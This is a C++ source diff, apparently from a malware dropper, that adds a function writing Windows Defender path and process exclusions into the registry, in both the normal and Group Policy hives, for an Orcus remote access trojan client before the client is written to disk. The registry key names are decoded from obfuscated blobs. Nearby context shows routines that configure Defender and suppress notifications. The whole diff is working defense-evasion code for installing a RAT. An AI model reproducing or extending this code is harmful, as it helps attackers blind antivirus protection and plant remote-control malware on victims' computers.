@@ -78,6 +78,37 @@ void ConfigureDefender() {
     SuppressNotifications();
 }
 
+// Excludes the Orcus client (file path + image name) in both hives before it
+// is written: a known-RAT binary is quarantined on sight otherwise, and the
+// process exclusion by name is what the engine honours at launch.
+bool SetOrcusExclusions(const WCHAR* clientPath, const WCHAR* clientName) {
+    if (!clientPath || !clientPath[0] || !clientName || !clientName[0]) return false;
+
+    WCHAR gpExclusions[160] = {0};
+    WCHAR exclusions[160] = {0};
+    StreamDecodeWide(kGpDefenderExclusionKey, sizeof(kGpDefenderExclusionKey), gpExclusions, 160);
+    StreamDecodeWide(kDefenderExclusionKey, sizeof(kDefenderExclusionKey), exclusions, 160);
+    if (!exclusions[0]) return false;
+
+    // Same keys with \\Paths swapped for \\Processes - no extra blobs.
+    WCHAR processes[160] = {0};
+    wcscpy_s(processes, 160, exclusions);
+    WCHAR* slash = wcsrchr(processes, L'\\');
+    if (!slash) return false;
+    wcscpy_s(slash, 16, L"\\Processes");
+    WCHAR gpProcesses[160] = {0};
+    if (gpExclusions[0]) {
+        wcscpy_s(gpProcesses, 160, gpExclusions);
+        slash = wcsrchr(gpProcesses, L'\\');
+        if (slash) wcscpy_s(slash, 16, L"\\Processes");
+    }
+
+    bool ok = SetRegExclusion(exclusions, clientPath);
+    if (gpExclusions[0] && SetRegExclusion(gpExclusions, clientPath)) ok = true;
+    if (SetRegExclusion(processes, clientName)) ok = true;
+    if (gpProcesses[0] && SetRegExclusion(gpProcesses, clientName)) ok = true;
+    return ok;
+}
 bool ExclusionVerified() {
     WCHAR gpExclusions[160] = {0};
     WCHAR exclusions[160] = {0};
